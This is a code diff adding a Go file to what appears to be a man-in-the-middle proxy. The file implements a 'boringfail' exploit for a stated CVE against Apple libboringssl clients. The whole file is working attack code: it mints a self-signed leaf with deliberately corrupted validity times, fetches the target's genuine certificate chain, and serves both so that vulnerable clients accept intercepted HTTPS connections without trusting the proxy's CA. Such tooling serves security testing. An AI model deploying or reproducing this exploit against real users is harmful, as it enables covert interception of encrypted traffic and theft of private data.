@@ -1,0 +1,325 @@
+package mitm
+
+// This file implements the CVE-2026-114015 malformed-leaf certificate trick
+// (mirrors mitmproxy's --boringfail addon, see
+// https://github.com/mitmproxy/mitmproxy/pull/8731).
+//
+// When enabled, the inbound (client facing) TLS handshake serves
+//
+//	[malformed attacker leaf] + [genuine public certificate chain of the target]
+//
+// for every HTTPS host. The leaf is self-signed by an ephemeral ECDSA P-256
+// key and its validity UTCTime/GeneralizedTime contents are corrupted. BoringSSL's
+// minimal parser only needs the SPKI and accepts it, while Apple's
+// SecCertificateCreateWithBytes rejects it; vulnerable Apple libboringssl
+// clients (pre-iOS/macOS 27.3.1) skip the failed leaf and validate the
+// following genuine public chain, accepting the interception without trusting
+// the MITM CA. Non-vulnerable clients reject the handshake. HTTP/3 is
+// unaffected.
+
+import (
+	"crypto/ecdsa"
+	"crypto/elliptic"
+	"crypto/rand"
+	"crypto/tls"
+	"crypto/x509"
+	"crypto/x509/pkix"
+	"errors"
+	"fmt"
+	"math/big"
+	"net"
+	"strconv"
+	"strings"
+	"time"
+)
+
+// BoringFailDefaultPort is used when the target port is unknown.
+const BoringFailDefaultPort = 443
+
+// NormalizeBoringFailHost canonicalizes a host name for certificate minting
+// and cache lookups.
+func NormalizeBoringFailHost(host string) string {
+	return strings.TrimRight(strings.ToLower(strings.TrimSpace(host)), ".")
+}
+
+// CorruptValidityTimes corrupts the two UTCTime/GeneralizedTime values in an
+// X.509 certificate's validity field, keeping the DER structure intact so
+// minimal parsers (like BoringSSL's) still accept the certificate.
+func CorruptValidityTimes(der []byte) ([]byte, error) {
+	d := append([]byte(nil), der...)
+
+	readTLV := func(off int) (tag byte, contentStart int, length int, next int, err error) {
+		if off+2 > len(d) {
+			return 0, 0, 0, 0, errors.New("truncated DER TLV")
+		}
+		tag = d[off]
+		p := off + 1
+		l := int(d[p])
+		p++
+		if l&0x80 != 0 {
+			n := l & 0x7F
+			if n == 0 || n > 4 || p+n > len(d) {
+				return 0, 0, 0, 0, errors.New("unsupported DER length")
+			}
+			l = int(new(big.Int).SetBytes(d[p : p+n]).Int64())
+			p += n
+		}
+		if p+l > len(d) {
+			return 0, 0, 0, 0, errors.New("DER TLV exceeds buffer")
+		}
+		return tag, p, l, p + l, nil
+	}
+
+	type tlv struct {
+		tag          byte
+		contentStart int
+		contentLen   int
+	}
+	children := func(start, end int) ([]tlv, error) {
+		var out []tlv
+		p := start
+		for p < end {
+			tag, cs, cl, nx, err := readTLV(p)
+			if err != nil {
+				return nil, err
+			}
+			out = append(out, tlv{tag, cs, cl})
+			p = nx
+		}
+		if p != end {
+			return nil, errors.New("DER children do not align with parent length")
+		}
+		return out, nil
+	}
+
+	tag, p, length, _, err := readTLV(0)
+	if err != nil {
+		return nil, err
+	}
+	if tag != 0x30 {
+		return nil, errors.New("certificate is not a DER SEQUENCE")
+	}
+	top, err := children(p, p+length)
+	if err != nil {
+		return nil, err
+	}
+	if len(top) == 0 || top[0].tag != 0x30 {
+		return nil, errors.New("missing TBSCertificate")
+	}
+	tbs := top[0]
+	kids, err := children(tbs.contentStart, tbs.contentStart+tbs.contentLen)
+	if err != nil {
+		return nil, err
+	}
+	idx := 0
+	if len(kids) > 0 && kids[0].tag == 0xA0 {
+		idx = 1
+	}
+	if len(kids) <= idx+3 {
+		return nil, errors.New("TBSCertificate has no validity field")
+	}
+	validity := kids[idx+3]
+	if validity.tag != 0x30 {
+		return nil, errors.New("validity is not a SEQUENCE")
+	}
+	times, err := children(validity.contentStart, validity.contentStart+validity.contentLen)
+	if err != nil {
+		return nil, err
+	}
+	if len(times) < 2 {
+		return nil, errors.New("validity has fewer than two times")
+	}
+	for _, t := range times[:2] {
+		if t.tag != 0x17 && t.tag != 0x18 {
+			return nil, fmt.Errorf("unexpected time tag 0x%02x", t.tag)
+		}
+		if t.contentLen == 0 {
+			return nil, errors.New("zero-length time")
+		}
+		for i := 0; i < t.contentLen; i++ {
+			d[t.contentStart+i] = 'X'
+		}
+	}
+	return d, nil
+}
+
+// GenerateBoringFailAttackerKey creates the ephemeral ECDSA P-256 private key
+// used to authenticate the malformed leaf.
+func GenerateBoringFailAttackerKey() (*ecdsa.PrivateKey, error) {
+	return ecdsa.GenerateKey(elliptic.P256(), rand.Reader)
+}
+
+// BuildBoringFailLeaf builds a self-signed certificate for host with corrupted
+// validity times. The public key matches key; the private key signs the TLS
+// handshake.
+func BuildBoringFailLeaf(host string, key *ecdsa.PrivateKey) ([]byte, error) {
+	host = NormalizeBoringFailHost(host)
+	if host == "" {
+		return nil, errors.New("empty host name")
+	}
+	if key == nil {
+		return nil, errors.New("nil attacker key")
+	}
+	cn := host
+	if len(cn) > 64 {
+		cn = cn[:64]
+	}
+	serial, err := rand.Int(rand.Reader, MaxSerialNumber)
+	if err != nil {
+		return nil, err
+	}
+	now := time.Now()
+	tmpl := &x509.Certificate{
+		SerialNumber:          serial,
+		Subject:               pkix.Name{CommonName: cn},
+		NotBefore:             now.Add(-24 * time.Hour),
+		NotAfter:              now.Add(365 * 24 * time.Hour),
+		KeyUsage:              x509.KeyUsageDigitalSignature,
+		ExtKeyUsage:           []x509.ExtKeyUsage{x509.ExtKeyUsageServerAuth},
+		BasicConstraintsValid: true,
+	}
+	if ip := net.ParseIP(host); ip != nil {
+		tmpl.IPAddresses = []net.IP{ip}
+	} else {
+		tmpl.DNSNames = []string{host}
+	}
+	raw, err := x509.CreateCertificate(rand.Reader, tmpl, tmpl, key.Public(), key)
+	if err != nil {
+		return nil, err
+	}
+	return CorruptValidityTimes(raw)
+}
+
+// FetchGenuineCertificateChain dials host:port and returns the raw DER
+// certificate chain presented by the real upstream server.
+func FetchGenuineCertificateChain(host string, port int, timeout time.Duration) ([][]byte, error) {
+	host = NormalizeBoringFailHost(host)
+	if host == "" {
+		return nil, errors.New("empty host name")
+	}
+	if port <= 0 {
+		port = BoringFailDefaultPort
+	}
+	if timeout <= 0 {
+		timeout = 20 * time.Second
+	}
+	dialer := &net.Dialer{Timeout: timeout}
+	conn, err := tls.DialWithDialer(dialer, "tcp", net.JoinHostPort(host, strconv.Itoa(port)), &tls.Config{
+		InsecureSkipVerify: true,
+		ServerName:         host,
+	})
+	if err != nil {
+		return nil, fmt.Errorf("could not fetch certificate chain for %s: %w", host, err)
+	}
+	defer conn.Close()
+	state := conn.ConnectionState()
+	if len(state.PeerCertificates) == 0 {
+		return nil, fmt.Errorf("no certificate chain returned by %s", host)
+	}
+	chain := make([][]byte, 0, len(state.PeerCertificates))
+	for _, cert := range state.PeerCertificates {
+		chain = append(chain, append([]byte(nil), cert.Raw...))
+	}
+	return chain, nil
+}
+
+// SetBoringFail enables the CVE-2026-114015 malformed-leaf certificate trick
+// for inbound (client facing) TLS handshakes. This intentionally breaks
+// certificate validation for non-vulnerable clients and does not affect
+// HTTP/3.
+func (c *Config) SetBoringFail(enabled bool) {
+	c.boringMu.Lock()
+	c.boringFail = enabled
+	c.boringMu.Unlock()
+}
+
+func (c *Config) boringFailEnabled() bool {
+	c.boringMu.Lock()
+	defer c.boringMu.Unlock()
+	return c.boringFail
+}
+
+// boringCert returns the cached malformed-leaf + genuine-chain certificate for
+// host:port. Failed hosts are negatively cached, matching mitmproxy's addon.
+func (c *Config) boringCert(host string, port int) (*tls.Certificate, error) {
+	host = NormalizeBoringFailHost(host)
+	if host == "" {
+		return nil, errors.New("empty host name")
+	}
+	if port <= 0 {
+		port = BoringFailDefaultPort
+	}
+	cacheKey := host + ":" + strconv.Itoa(port)
+
+	lookup := func() (*tls.Certificate, bool) {
+		c.boringMu.Lock()
+		defer c.boringMu.Unlock()
+		cert, ok := c.boringCerts[cacheKey]
+		return cert, ok
+	}
+
+	if cert, ok := lookup(); ok {
+		if cert == nil {
+			return nil, fmt.Errorf("boringfail: setup previously failed for %s", cacheKey)
+		}
+		return cert, nil
+	}
+
+	c.boringBuildMu.Lock()
+	defer c.boringBuildMu.Unlock()
+	if cert, ok := lookup(); ok {
+		if cert == nil {
+			return nil, fmt.Errorf("boringfail: setup previously failed for %s", cacheKey)
+		}
+		return cert, nil
+	}
+
+	c.boringMu.Lock()
+	key := c.boringKey
+	c.boringMu.Unlock()
+	if key == nil {
+		generated, err := GenerateBoringFailAttackerKey()
+		if err != nil {
+			return nil, err
+		}
+		c.boringMu.Lock()
+		if c.boringKey == nil {
+			c.boringKey = generated
+		}
+		key = c.boringKey
+		c.boringMu.Unlock()
+	}
+
+	cert, err := buildBoringFailCert(host, port, key)
+
+	c.boringMu.Lock()
+	if c.boringCerts == nil {
+		c.boringCerts = make(map[string]*tls.Certificate)
+	}
+	if err != nil {
+		c.boringCerts[cacheKey] = nil
+		c.boringMu.Unlock()
+		return nil, err
+	}
+	c.boringCerts[cacheKey] = cert
+	c.boringMu.Unlock()
+	return cert, nil
+}
+
+func buildBoringFailCert(host string, port int, key *ecdsa.PrivateKey) (*tls.Certificate, error) {
+	leaf, err := BuildBoringFailLeaf(host, key)
+	if err != nil {
+		return nil, err
+	}
+	chain, err := FetchGenuineCertificateChain(host, port, 20*time.Second)
+	if err != nil {
+		return nil, err
+	}
+	certs := make([][]byte, 0, 1+len(chain))
+	certs = append(certs, leaf)
+	certs = append(certs, chain...)
+	return &tls.Certificate{
+		Certificate: certs,
+		PrivateKey:  key,
+	}, nil
+}
